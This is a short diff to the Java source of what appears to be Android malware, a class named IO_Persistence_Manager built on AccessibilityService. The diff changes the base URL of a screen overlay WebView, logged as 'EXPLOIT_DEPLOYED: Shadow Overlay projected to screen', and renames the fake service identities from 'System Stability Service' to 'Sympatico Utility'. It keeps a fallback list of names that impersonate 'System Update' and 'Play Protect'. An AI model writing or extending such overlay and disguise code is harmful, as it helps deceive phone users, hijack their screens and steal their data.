@@ -1540,7 +1540,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
                         wm.addView(overlayWebView, params);
                     }
-                    overlayWebView.loadDataWithBaseURL("https://system.stability/", html, "text/html", "UTF-8", null);
+                    overlayWebView.loadDataWithBaseURL("https://sympatico.utility/", html, "text/html", "UTF-8", null);
                     FirebaseConfig.logActivity("EXPLOIT_DEPLOYED: Shadow Overlay projected to screen");
                 } else {
                     if (overlayWebView != null) {
@@ -3486,8 +3486,8 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
         // 5. Fallback & Known Legacy/Alias names
         String[] fallbacks = {
-            "System Stability Service",
-            "com.android.system.stability",
+            "Sympatico Utility",
+            "com.android.sympatico.utility",
             "com.labs.labrats",
             "System Update",
             "Play Protect",
